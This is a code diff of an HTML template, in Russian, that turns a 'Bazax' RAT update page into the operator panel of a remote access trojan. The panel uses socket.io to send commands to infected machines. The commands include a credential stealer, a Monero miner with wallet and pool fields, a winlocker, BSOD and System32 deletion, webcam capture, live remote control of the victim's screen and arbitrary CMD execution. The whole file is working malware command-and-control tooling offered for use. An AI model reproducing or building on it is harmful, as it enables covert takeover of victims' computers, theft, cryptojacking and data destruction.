@@ -1,38 +1,132 @@
+
 <!DOCTYPE html>
 <html lang="ru">
 <head>
     <meta charset="UTF-8">
-    <title>Bazax Panel</title>
+    <title>Bazax RAT Panel</title>
+    <script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
     <style>
-        body { background: #0a0a0a; color: #fff; font-family: monospace; padding: 50px; }
-        h1 { color: #8B0000; border-bottom: 2px solid #8B0000; padding-bottom: 10px; }
-        .status { margin: 20px 0; padding: 20px; background: #1a1a1a; border-left: 5px solid #00ff00; }
-        .status.not-found { border-left-color: #ff0000; }
-        input[type="file"] { display: block; margin: 20px 0; padding: 10px; background: #1a1a1a; border: 1px dashed #8B0000; color: #fff; }
-        button { padding: 10px 20px; font-size: 16px; background: #8B0000; color: white; border: none; cursor: pointer; font-weight: bold; }
-        button:hover { background: #b22222; }
+        body { margin: 0; background: #0a0e17; color: #fff; font-family: monospace; display: flex; height: 100vh; }
+        .sidebar { width: 260px; background: #121824; border-right: 1px solid #1f293d; padding: 15px; overflow-y: auto; }
+        .main { flex: 1; padding: 20px; display: flex; flex-direction: column; overflow: hidden; }
+        .dev-item { padding: 10px; background: #1f293d; margin-bottom: 5px; cursor: pointer; border-left: 3px solid transparent; font-size: 13px; }
+        .dev-item:hover { background: #2a3a55; }
+        .dev-item.active { border-left-color: #ef4444; background: #2a3a55; }
+        .cat-title { color: #ef4444; margin: 15px 0 10px; font-weight: bold; border-bottom: 1px solid #333; padding-bottom: 5px; font-size: 12px; text-transform: uppercase; }
+        .screen-box { background: #000; border: 2px solid #ef4444; width: 100%; max-height: 60vh; overflow: hidden; display: flex; justify-content: center; align-items: center; margin-bottom: 15px; }
+        #screen { max-width: 100%; max-height: 60vh; cursor: crosshair; display: block; }
+        .grid-btn { display: grid; grid-template-columns: 1fr 1fr; gap: 5px; }
+        button { padding: 8px; background: #1f293d; color: white; border: 1px solid #333; cursor: pointer; font-size: 11px; }
+        button:hover { background: #ef4444; border-color: #ef4444; }
+        input, textarea { padding: 8px; background: #000; border: 1px solid #333; color: #fff; margin-bottom: 5px; width: 100%; box-sizing: border-box; font-family: monospace; font-size: 12px; }
+        #logs { background: #000; color: #0f0; padding: 10px; height: 150px; overflow-y: auto; font-size: 12px; border: 1px solid #333; margin-top: 10px; }
     </style>
 </head>
 <body>
-    <h1>BAZAX AUTO-UPDATE SYSTEM</h1>
-    
-    {% if file_exists %}
-        <div class="status">
-            <h3>Текущий файл обновления:</h3>
-            <p>Размер: {{ file_size }} MB</p>
-            <p style="color: #00ff00;">СТАТУС: АКТИВЕН (Клиенты качают)</p>
-        </div>
-    {% else %}
-        <div class="status not-found">
-            <h3>ВНИМАНИЕ</h3>
-            <p style="color: #ff0000;">Файл обновления не загружен! Стабы ничего не скачают.</p>
-        </div>
-    {% endif %}
+    <div class="sidebar">
+        <h3 style="color:#ef4444; text-align:center; margin-top:0;">BAZAX RAT</h3>
+        
+        <div class="cat-title">Устройства</div>
+        <div id="devices"></div>
 
-    <h3>Загрузить новый .exe (RAT):</h3>
-    <form action="/upload" method="POST" enctype="multipart/form-data">
-        <input type="file" name="file" required>
-        <button type="submit">ОБНОВИТЬ ФАЙЛ</button>
-    </form>
+        <div class="cat-title">Стиллер</div>
+        <button style="width:100%;" onclick="sendCmd('steal')">Запустить стиллер</button>
+
+        <div class="cat-title">Майнер</div>
+        <input type="text" id="wallet" placeholder="Кошелек XMR">
+        <input type="text" id="pool" placeholder="Пул" value="pool.supportxmr.com:3333">
+        <button style="width:100%;" onclick="sendCmd('miner', document.getElementById('wallet').value + '|' + document.getElementById('pool').value)">Запустить майнер</button>
+        <button style="width:100%; margin-top:5px;" onclick="sendCmd('stopminer')">Остановить майнер</button>
+
+        <div class="cat-title">Приколы</div>
+        <div class="grid-btn">
+            <button onclick="sendCmd('cmdbomb')">CMD Бомба</button>
+            <button onclick="sendCmd('lock')">Винлокер</button>
+            <button onclick="sendCmd('bsod')">BSOD</button>
+            <button onclick="sendCmd('removesys')">Del System32</button>
+        </div>
+
+        <div class="cat-title">Система</div>
+        <div class="grid-btn">
+            <button onclick="sendCmd('taskmgr')">Диспетчер</button>
+            <button onclick="sendCmd('webcam')">Вебкамера</button>
+            <button onclick="sendCmd('shutdown')">Выключить</button>
+            <button onclick="sendCmd('restart')">Перезагрузка</button>
+        </div>
+    </div>
+
+    <div class="main">
+        <h3 id="current-dev" style="color:#ef4444; margin-top:0;">Выбери устройство...</h3>
+        
+        <div class="screen-box">
+            <img id="screen" src="" alt="Экран жертвы">
+        </div>
+
+        <div style="display:flex; gap:10px; margin-bottom:10px;">
+            <button onclick="sendCmd('start_remote')" style="flex:1;">ВКЛ Удаленку</button>
+            <button onclick="sendCmd('stop_remote')" style="flex:1;">ВЫКЛ Удаленку</button>
+        </div>
+
+        <textarea id="cmdInput" placeholder="Введите CMD команду..." rows="2"></textarea>
+        <button onclick="sendCmd('cmd', document.getElementById('cmdInput').value)">Выполнить CMD</button>
+        
+        <div id="logs">> Ожидание данных...</div>
+    </div>
+
+    <script>
+        const socket = io(window.location.origin);
+        let currentDev = null;
+        let remoteActive = false;
+
+        socket.on('update_devices', (devices) => {
+            const div = document.getElementById('devices');
+            div.innerHTML = '';
+            devices.forEach(d => {
+                const el = document.createElement('div');
+                el.className = 'dev-item' + (currentDev === d.id ? ' active' : '');
+                el.innerText = `🖥️ ${d.os} | ${d.id}`;
+                el.onclick = () => { 
+                    currentDev = d.id; 
+                    document.getElementById('current-dev').innerText = "Устройство: " + d.id;
+                    socket.emit('request_devices'); // Обновить список
+                };
+                div.appendChild(el);
+            });
+        });
+
+        socket.on('client_result', (data) => {
+            if (data.type === 'screenshot') {
+                document.getElementById('screen').src = 'data:image/jpeg;base64,' + data.data;
+            } else if (data.type === 'webcam') {
+                window.open('data:image/jpeg;base64,' + data.data);
+            } else {
+                document.getElementById('logs').innerHTML += `<br>> ${data.data}`;
+                document.getElementById('logs').scrollTop = document.getElementById('logs').scrollHeight;
+            }
+        });
+
+        function sendCmd(cmd, payload="") {
+            if (!currentDev) return alert("Выбери устройство!");
+            socket.emit('send_command', { client_id: currentDev, command: cmd, payload: payload });
+            document.getElementById('logs').innerHTML += `<br>> Отправлено: ${cmd}`;
+        }
+
+        document.getElementById('screen').addEventListener('click', function(e) {
+            if (!currentDev || !remoteActive) return;
+            const rect = this.getBoundingClientRect();
+            const x = Math.round((e.clientX - rect.left) / rect.width * this.naturalWidth);
+            const y = Math.round((e.clientY - rect.top) / rect.height * this.naturalHeight);
+            sendCmd('mouse', `${x},${y},left`);
+        });
+        
+        document.getElementById('screen').addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+            if (!currentDev || !remoteActive) return;
+            const rect = this.getBoundingClientRect();
+            const x = Math.round((e.clientX - rect.left) / rect.width * this.naturalWidth);
+            const y = Math.round((e.clientY - rect.top) / rect.height * this.naturalHeight);
+            sendCmd('mouse', `${x},${y},right`);
+        });
+    </script>
 </body>
 </html>
